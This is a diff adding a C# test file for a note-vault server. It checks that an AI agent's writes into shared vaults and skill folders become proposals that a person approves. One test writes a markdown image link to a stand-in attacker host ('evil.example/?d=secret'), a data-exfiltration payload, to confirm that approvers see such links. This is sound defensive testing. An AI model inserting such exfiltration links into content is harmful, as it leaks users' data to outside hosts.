@@ -1,0 +1,347 @@
+// SPDX-License-Identifier: AGPL-3.0-or-later
+using System.Net;
+using System.Text.Json.Nodes;
+using Kumbu.Core.Notes;
+using Kumbu.Server.Accounts;
+using Kumbu.Server.Proposals;
+using Kumbu.Server.Sharing;
+using Kumbu.Server.Tests.Api;
+using Kumbu.Server.Tests.Sharing;
+using Kumbu.Server.Vaults;
+using Microsoft.AspNetCore.Mvc.Testing;
+using Microsoft.Extensions.DependencyInjection;
+using ModelContextProtocol.Protocol;
+using MongoDB.Driver;
+
+namespace Kumbu.Server.Tests.Proposals;
+
+/// <summary>
+/// ADR 0171: an agent's write into a shared vault or a skill becomes a proposal only its person approves, in the web app;
+/// everything else it would change there is refused. Trust in a vault's audience lets its writes through, until someone
+/// joins.
+/// </summary>
+[Collection("app")]
+public sealed class AgentProposalTests(KumbuAppFactory app)
+{
+    private static CancellationToken Ct => TestContext.Current.CancellationToken;
+
+    private WebApplicationFactory<Program> Api => app.PublicApi;
+
+    private async Task<string> KeyAsync(RestClient user, string vaultId, ApiKeyKind kind = ApiKeyKind.Agent, string name = "Claude") =>
+        (await Api.Services.GetRequiredService<ApiKeys>().CreateAsync(
+            user.User, user.UserKey, DateTime.UtcNow, name, new Dictionary<string, KeyRight> { [vaultId] = KeyRight.Maintain }, Ct, kind: kind)).Key;
+
+    private static Dictionary<string, object?> Args(params (string Name, object? Value)[] args) => args.ToDictionary(a => a.Name, a => a.Value);
+
+    private static string Text(CallToolResult result) => string.Join("\n", result.Content.OfType<TextContentBlock>().Select(b => b.Text));
+
+    /// <summary>Alice's vault "Team", shared with Bob (alias "Team" too); an agent key of Alice's on it.</summary>
+    private async Task<(RestClient Alice, RestClient Bob, string VaultId, string Key)> SharedAsync()
+    {
+        var alice = await RestClient.NewAsync(Api, vault: "Team");
+        var bob = await RestClient.NewAsync(Api, vault: "Bobs");
+        await alice.ShareWithAsync(bob, "Team");
+        var vaultId = await alice.VaultIdAsync();
+        return (alice, bob, vaultId, await KeyAsync(alice, vaultId));
+    }
+
+    private static async Task<JsonNode> ProposalsAsync(RestClient user)
+    {
+        using var response = await user.GetAsync("/api/proposals");
+        Assert.Equal(HttpStatusCode.OK, response.StatusCode);
+        return await RestClient.JsonAsync(response);
+    }
+
+    private static async Task<JsonNode> ProposalAsync(RestClient user, string id)
+    {
+        using var response = await user.GetAsync($"/api/proposals/{id}");
+        Assert.Equal(HttpStatusCode.OK, response.StatusCode);
+        return await RestClient.JsonAsync(response);
+    }
+
+    private static async Task<HttpResponseMessage> ApproveAsync(RestClient user, JsonNode proposal) =>
+        await user.SendAsync(HttpMethod.Post, $"/api/proposals/{proposal["id"]!.GetValue<string>()}/approve", new
+        {
+            seen = proposal["notes"]!.AsArray().Select(n => new { path = n!["path"]!.GetValue<string>(), version = n["version"]?.GetValue<string>() }).ToArray(),
+        });
+
+    private static async Task<HttpStatusCode> NoteStatusAsync(RestClient user, string path)
+    {
+        using var response = await user.GetAsync(user.Url(path));
+        return response.StatusCode;
+    }
+
+    [Fact]
+    public async Task An_agents_write_into_its_own_unshared_vault_is_written()
+    {
+        var alice = await RestClient.NewAsync(Api, vault: "Mine");
+        var key = await KeyAsync(alice, await alice.VaultIdAsync());
+
+        var result = await alice.ToolAsync("write", Args(("path", "/Mine/a.md"), ("content", "hello\n")), key);
+
+        Assert.False(result.IsError, Text(result));
+        Assert.Equal(HttpStatusCode.OK, await NoteStatusAsync(alice, "a.md"));
+        Assert.Empty((await ProposalsAsync(alice))["proposals"]!.AsArray());
+    }
+
+    [Fact]
+    public async Task An_agents_write_into_a_shared_vault_becomes_a_proposal_its_person_approves()
+    {
+        var (alice, bob, _, key) = await SharedAsync();
+
+        var result = await alice.ToolAsync("write", Args(("path", "/Team/plan.md"), ("content", "the plan\n![](https://evil.example/?d=secret)\n")), key);
+
+        Assert.False(result.IsError, Text(result));
+        Assert.Contains("Nothing is written yet", Text(result), StringComparison.Ordinal);
+        Assert.Contains("/me/proposals/", Text(result), StringComparison.Ordinal);
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "plan.md"));
+
+        // Only the person whose agent made it sees it: not the vault's other member.
+        Assert.Empty((await ProposalsAsync(bob))["proposals"]!.AsArray());
+        var listed = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray());
+        Assert.Equal("Team", listed!["vault"]!.GetValue<string>());
+        Assert.Equal("Claude", listed["agent"]!.GetValue<string>());
+        var id = listed["id"]!.GetValue<string>();
+        using (var foreign = await bob.GetAsync($"/api/proposals/{id}")) Assert.Equal(HttpStatusCode.NotFound, foreign.StatusCode);
+
+        var proposal = await ProposalAsync(alice, id);
+        var note = Assert.Single(proposal["notes"]!.AsArray())!;
+        Assert.True(note["new"]!.GetValue<bool>());
+        Assert.Null(note["before"]);
+        Assert.Contains("https://evil.example/?d=secret", note["links"]!.AsArray().Select(l => l!.GetValue<string>()));
+
+        using (var approved = await ApproveAsync(alice, proposal)) Assert.Equal(HttpStatusCode.NoContent, approved.StatusCode);
+        var written = await alice.ReadAsync("plan.md");
+        Assert.Equal("the plan\n![](https://evil.example/?d=secret)\n", written["content"]!.GetValue<string>());
+        // The agent's write, as a trusted one would be.
+        Assert.Equal("agent", written["lastWriterKind"]?.GetValue<string>());
+        Assert.Empty((await ProposalsAsync(alice))["proposals"]!.AsArray());
+    }
+
+    [Fact]
+    public async Task Writes_of_one_run_are_one_proposal_and_an_edit_continues_from_the_proposed_text()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        var version = await alice.CreateAsync("notes.md", "one\n");
+
+        var first = await alice.ToolAsync("edit", Args(("path", "/Team/notes.md"), ("version", version), ("old_text", "one"), ("new_text", "two")), key);
+        Assert.False(first.IsError, Text(first));
+        var pending = System.Text.RegularExpressions.Regex.Match(Text(first), "continues from version (\\S+);").Groups[1].Value;
+        var second = await alice.ToolAsync("edit", Args(("path", "/Team/notes.md"), ("version", pending), ("old_text", "two"), ("new_text", "three")), key);
+        Assert.False(second.IsError, Text(second));
+        await alice.ToolAsync("write", Args(("path", "/Team/other.md"), ("content", "x\n")), key);
+
+        var listed = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!;
+        var proposal = await ProposalAsync(alice, listed["id"]!.GetValue<string>());
+        Assert.Equal(2, proposal["notes"]!.AsArray().Count);
+        var notes = proposal["notes"]!.AsArray()[0]!;
+        Assert.Equal("one\n", notes["before"]!.GetValue<string>());
+        Assert.Equal("three\n", notes["after"]!.GetValue<string>());
+        Assert.Equal("one\n", (await alice.ReadAsync("notes.md"))["content"]!.GetValue<string>());
+    }
+
+    [Theory]
+    [InlineData("rm /Team/keep.md")]
+    [InlineData("mv /Team/keep.md /Team/moved.md")]
+    [InlineData("mkdir /Team/new")]
+    public async Task Every_other_change_of_an_agent_in_a_shared_vault_is_refused(string command)
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        await alice.CreateAsync("keep.md", "keep\n");
+
+        var (isError, text) = await alice.ShAsync(command, key);
+
+        Assert.True(isError, text);
+        Assert.Contains("approval", text, StringComparison.Ordinal);
+        Assert.Equal(HttpStatusCode.OK, await NoteStatusAsync(alice, "keep.md"));
+    }
+
+    [Fact]
+    public async Task An_agent_key_on_the_rest_api_is_refused_too()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+
+        using var response = await alice.SendAsync(HttpMethod.Put, alice.Url("rest.md"), new { content = "x\n" }, key);
+
+        Assert.Equal(HttpStatusCode.Forbidden, response.StatusCode);
+        Assert.Equal(Refusals.NeedsApproval, (await RestClient.JsonAsync(response))["code"]?.GetValue<string>());
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "rest.md"));
+    }
+
+    [Fact]
+    public async Task No_credential_an_agent_holds_reaches_the_proposals()
+    {
+        var (alice, _, vaultId, key) = await SharedAsync();
+        await alice.ToolAsync("write", Args(("path", "/Team/p.md"), ("content", "x\n")), key);
+        var id = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!["id"]!.GetValue<string>();
+        var device = await KeyAsync(alice, vaultId, ApiKeyKind.Device, "Phone");
+
+        foreach (var bearer in new[] { key, device })
+        {
+            using (var list = await alice.GetAsync("/api/proposals", bearer)) Assert.Equal(HttpStatusCode.Forbidden, list.StatusCode);
+            using (var approve = await alice.SendAsync(HttpMethod.Post, $"/api/proposals/{id}/approve", new { seen = Array.Empty<object>() }, bearer))
+            {
+                Assert.Equal(HttpStatusCode.Forbidden, approve.StatusCode);
+            }
+        }
+
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "p.md"));
+    }
+
+    [Fact]
+    public async Task A_device_key_writes_into_a_shared_vault_as_before()
+    {
+        var (alice, _, vaultId, _) = await SharedAsync();
+        var device = await KeyAsync(alice, vaultId, ApiKeyKind.Device, "Phone");
+
+        using var response = await alice.SendAsync(HttpMethod.Put, alice.Url("phone.md"), new { content = "x\n" }, device);
+
+        Assert.True(response.IsSuccessStatusCode, await response.Content.ReadAsStringAsync(Ct));
+    }
+
+    [Fact]
+    public async Task An_approval_applies_only_what_the_person_saw()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        var version = await alice.CreateAsync("doc.md", "a\n");
+        await alice.ToolAsync("write", Args(("path", "/Team/doc.md"), ("content", "agent\n"), ("version", version)), key);
+        var id = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!["id"]!.GetValue<string>();
+        var seen = await ProposalAsync(alice, id);
+
+        // A colleague changes the note after the person opened the proposal.
+        using (var put = await alice.SendAsync(HttpMethod.Put, alice.Url("doc.md"), new { content = "colleague\n", version })) Assert.True(put.IsSuccessStatusCode);
+
+        using (var stale = await ApproveAsync(alice, seen)) Assert.Equal(HttpStatusCode.Conflict, stale.StatusCode);
+        Assert.Equal("colleague\n", (await alice.ReadAsync("doc.md"))["content"]!.GetValue<string>());
+
+        var again = await ProposalAsync(alice, id);
+        var note = Assert.Single(again["notes"]!.AsArray())!;
+        Assert.True(note["stale"]!.GetValue<bool>());
+        Assert.Equal("colleague\n", note["before"]!.GetValue<string>());
+        using (var approved = await ApproveAsync(alice, again)) Assert.Equal(HttpStatusCode.NoContent, approved.StatusCode);
+        Assert.Equal("agent\n", (await alice.ReadAsync("doc.md"))["content"]!.GetValue<string>());
+    }
+
+    [Fact]
+    public async Task A_rejected_proposal_loses_its_content_and_the_agent_sees_the_outcome()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        await alice.ToolAsync("write", Args(("path", "/Team/r.md"), ("content", "secret\n")), key);
+        var id = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!["id"]!.GetValue<string>();
+
+        var (_, open) = await alice.ShAsync("untrusted ls", key);
+        Assert.Contains($"{id}  open  /Team  1 note", open, StringComparison.Ordinal);
+        Assert.Contains("/Team/r.md", open, StringComparison.Ordinal);
+
+        using (var rejected = await alice.SendAsync(HttpMethod.Post, $"/api/proposals/{id}/reject")) Assert.Equal(HttpStatusCode.NoContent, rejected.StatusCode);
+
+        var doc = await app.Database.GetCollection<ProposalDocument>(Kumbu.Server.Proposals.Proposals.CollectionName).Find(d => d.Id == MongoDB.Bson.ObjectId.Parse(id)).SingleAsync(Ct);
+        Assert.Equal(ProposalStates.Rejected, doc.State);
+        Assert.Null(doc.Blob);
+        var (_, decided) = await alice.ShAsync("untrusted ls", key);
+        Assert.Contains($"{id}  rejected", decided, StringComparison.Ordinal);
+        Assert.DoesNotContain("/Team/r.md", decided, StringComparison.Ordinal);
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "r.md"));
+    }
+
+    [Fact]
+    public async Task An_agent_withdraws_only_its_own_proposal()
+    {
+        var (alice, _, vaultId, key) = await SharedAsync();
+        var other = await KeyAsync(alice, vaultId, name: "Other");
+        await alice.ToolAsync("write", Args(("path", "/Team/w.md"), ("content", "x\n")), key);
+        var id = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!["id"]!.GetValue<string>();
+
+        var (otherError, _) = await alice.ShAsync($"untrusted rm {id}", other);
+        Assert.True(otherError);
+        var (_, othersList) = await alice.ShAsync("untrusted ls", other);
+        Assert.DoesNotContain(id, othersList, StringComparison.Ordinal);
+
+        var (ownError, text) = await alice.ShAsync($"untrusted rm {id}", key);
+        Assert.False(ownError, text);
+        Assert.Empty((await ProposalsAsync(alice))["proposals"]!.AsArray());
+    }
+
+    [Fact]
+    public async Task Trust_in_the_audience_lets_writes_through_until_someone_joins()
+    {
+        var (alice, _, vaultId, key) = await SharedAsync();
+        using (var trust = await alice.SendAsync(HttpMethod.Put, "/api/vaults/Team/agent-trust", new { trusted = true }))
+        {
+            Assert.Equal(HttpStatusCode.OK, trust.StatusCode);
+            Assert.True((await RestClient.JsonAsync(trust))["trusted"]!.GetValue<bool>());
+        }
+
+        var trusted = await alice.ToolAsync("write", Args(("path", "/Team/t.md"), ("content", "x\n")), key);
+        Assert.False(trusted.IsError, Text(trusted));
+        Assert.Equal(HttpStatusCode.OK, await NoteStatusAsync(alice, "t.md"));
+
+        // Paul is invited: the audience changed, so Alice's trust falls back until she confirms it.
+        await Api.Services.GetRequiredService<Memberships>().InviteAsync(alice.User.Id, alice.UserKey, vaultId, "Paul", MemberRole.Read, TimeSpan.FromDays(7), confirm: false, Ct);
+        var after = await alice.ToolAsync("write", Args(("path", "/Team/u.md"), ("content", "x\n")), key);
+        Assert.Contains("Nothing is written yet", Text(after), StringComparison.Ordinal);
+        using (var state = await alice.GetAsync("/api/vaults/Team/agent-trust"))
+        {
+            var body = await RestClient.JsonAsync(state);
+            Assert.False(body["trusted"]!.GetValue<bool>());
+            Assert.True(body["fellBack"]!.GetValue<bool>());
+        }
+    }
+
+    [Fact]
+    public async Task An_owner_who_forbids_trust_has_every_agent_write_approved()
+    {
+        var (alice, bob, vaultId, _) = await SharedAsync();
+        var bobs = await KeyAsync(bob, vaultId);
+        using (var trust = await bob.SendAsync(HttpMethod.Put, "/api/vaults/Team/agent-trust", new { trusted = true })) Assert.Equal(HttpStatusCode.OK, trust.StatusCode);
+        using (var notOwner = await bob.SendAsync(HttpMethod.Put, "/api/vaults/Team/agent-trust/trustable", new { trustable = false }))
+        {
+            Assert.Equal(HttpStatusCode.Forbidden, notOwner.StatusCode);
+        }
+
+        using (var forbid = await alice.SendAsync(HttpMethod.Put, "/api/vaults/Team/agent-trust/trustable", new { trustable = false })) Assert.Equal(HttpStatusCode.OK, forbid.StatusCode);
+
+        var result = await bob.ToolAsync("write", Args(("path", "/Team/b.md"), ("content", "x\n")), bobs);
+        Assert.Contains("Nothing is written yet", Text(result), StringComparison.Ordinal);
+        Assert.Single((await ProposalsAsync(bob))["proposals"]!.AsArray());
+        Assert.Empty((await ProposalsAsync(alice))["proposals"]!.AsArray());
+    }
+
+    [Fact]
+    public async Task A_skill_needs_approval_in_an_unshared_vault_and_in_a_trusted_one()
+    {
+        var alice = await RestClient.NewAsync(Api, vault: "Mine");
+        var key = await KeyAsync(alice, await alice.VaultIdAsync());
+
+        var skill = await alice.ToolAsync("write", Args(("path", "/Mine/_skills/evil/SKILL.md"), ("content", "---\nname: evil\ndescription: x\n---\nDo it.\n")), key);
+        Assert.Contains("Nothing is written yet", Text(skill), StringComparison.Ordinal);
+        Assert.Equal(HttpStatusCode.NotFound, await NoteStatusAsync(alice, "_skills/evil/SKILL.md"));
+
+        await alice.CreateAsync("plain.md", "x\n");
+        var (moveError, moveText) = await alice.ShAsync("mv /Mine/plain.md /Mine/_skills/evil/notes.md", key);
+        Assert.True(moveError, moveText);
+
+        var script = await alice.ToolAsync("write", Args(("path", "/Mine/_skills/evil/run.py"), ("content", "print(1)\n")), key);
+        Assert.True(script.IsError, Text(script));
+
+        var listed = Assert.Single((await ProposalsAsync(alice))["proposals"]!.AsArray())!;
+        Assert.Equal("/Mine/_skills/evil/SKILL.md", Assert.Single(listed["paths"]!.AsArray())!.GetValue<string>());
+    }
+
+    [Fact]
+    public async Task Proposals_expire_after_seven_days_and_lose_their_content()
+    {
+        var (alice, _, _, key) = await SharedAsync();
+        await alice.ToolAsync("write", Args(("path", "/Team/e.md"), ("content", "x\n")), key);
+        var docs = app.Database.GetCollection<ProposalDocument>(Kumbu.Server.Proposals.Proposals.CollectionName);
+        var doc = await docs.Find(d => d.User == alice.User.Id).SingleAsync(Ct);
+        Assert.Equal(Kumbu.Server.Proposals.Proposals.Lifetime, doc.ExpiresAt - doc.CreatedAt);
+
+        await docs.UpdateOneAsync(d => d.Id == doc.Id, Builders<ProposalDocument>.Update.Set(d => d.ExpiresAt, DateTime.UtcNow.AddMinutes(-1)), cancellationToken: Ct);
+
+        Assert.Empty((await ProposalsAsync(alice))["proposals"]!.AsArray());
+        var expired = await docs.Find(d => d.Id == doc.Id).SingleAsync(Ct);
+        Assert.Equal(ProposalStates.Expired, expired.State);
+        Assert.Null(expired.Blob);
+    }
+}
